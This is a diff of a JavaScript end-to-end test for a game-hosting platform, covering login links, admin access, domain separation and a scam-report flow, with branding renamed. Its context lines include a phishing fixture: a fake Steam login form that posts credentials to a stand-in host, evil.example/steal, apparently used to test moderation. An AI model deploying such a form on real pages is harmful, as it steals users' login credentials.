@@ -14,16 +14,16 @@ const PORT = 8000 + Math.floor(Math.random() * 900);
 const APP = `http://localhost:${PORT}`;
 const GAMES = `http://127.0.0.1:${PORT}`;
 const ROOT = path.join(__dirname, "..");
-const FIXTURE = fs.readFileSync(path.join(__dirname, "fixtures", "kreidejagd-artifact.html"));
+const FIXTURE = fs.readFileSync(path.join(__dirname, "fixtures", "example-game-artifact.html"));
 const PHISH = `<!doctype html><html><head><title>Gratis Skins</title></head><body>
   <h1>Steam Login</h1><form action="https://evil.example/steal" method="post"><input name="u"><input type="password" name="p"><button>Anmelden</button></form></body></html>`;
 const SHOTS = process.env.SHOTS ? path.join(ROOT, "screenshots") : null;
 const ok = (m) => console.log("✓", m);
 const shot = (page, name) => SHOTS && page.screenshot({ path: path.join(SHOTS, name) });
-const H = { "x-requested-with": "spielhafen", "content-type": "application/json" };
+const H = { "x-requested-with": "app", "content-type": "application/json" };
 
 // Login-Link einlösen wie die Bestätigungsseite (/auth/verify zeigt nur einen Knopf, erst der POST meldet an)
-const redeem = (link) => { const u = new URL(link); return fetch(u.origin + "/auth/verify", { method: "POST", headers: { "content-type": "application/json", "x-requested-with": "spielhafen" }, body: JSON.stringify({ token: u.searchParams.get("token"), next: u.searchParams.get("next") }) }); };
+const redeem = (link) => { const u = new URL(link); return fetch(u.origin + "/auth/verify", { method: "POST", headers: { "content-type": "application/json", "x-requested-with": "app" }, body: JSON.stringify({ token: u.searchParams.get("token"), next: u.searchParams.get("next") }) }); };
 async function login(email) {
   const r = await fetch(APP + "/auth/login", { method: "POST", headers: H, body: JSON.stringify({ email }) });
   const { devLink } = await r.json();
@@ -53,7 +53,7 @@ const admin = (cookie, p, body, method = "POST") => fetch(APP + "/api/admin/" + 
     ok("Nur Admins kommen in /api/admin");
 
     // 1. Getrennte Domains
-    const clean = await (await upload(key, FIXTURE, "Kreidejagd")).json();
+    const clean = await (await upload(key, FIXTURE, "Example Game")).json();
     assert.ok(clean.url.startsWith(GAMES + "/g/"), clean.url);
     assert.equal(clean.status, "active");
     assert.equal((await fetch(GAMES + "/dashboard", { redirect: "manual" })).status, 404);
@@ -83,14 +83,14 @@ const admin = (cookie, p, body, method = "POST") => fetch(APP + "/api/admin/" + 
     player.on("pageerror", (e) => errors.push(e.message));
     await player.goto(clean.url);
     await player.waitForFunction(() => location.search.includes("room="));
-    const bar = player.locator("#__spielhafen");
-    assert.match(await bar.evaluate(el => el.shadowRoot.textContent), /Hosted with Spielhafen/);
+    const bar = player.locator("#__hostbar");
+    assert.match(await bar.evaluate(el => el.shadowRoot.textContent), /Hosted with Lobbly/);
     await shot(player, "moderation-1-spiel-leiste.png");
     const [form] = await Promise.all([guests.waitForEvent("page"), bar.locator(".report").click()]);
     form.on("pageerror", (e) => errors.push(e.message));
     await form.waitForURL(new RegExp(`^${APP}/report\\?game=${clean.id}`));
     await form.waitForSelector("input[value=scam]");
-    assert.equal(await form.textContent("#title"), "Kreidejagd");
+    assert.equal(await form.textContent("#title"), "Example Game");
     await form.check("input[value=scam]");
     await form.fill("#text", "Will meine Daten.");
     await shot(form, "moderation-2-melden.png");
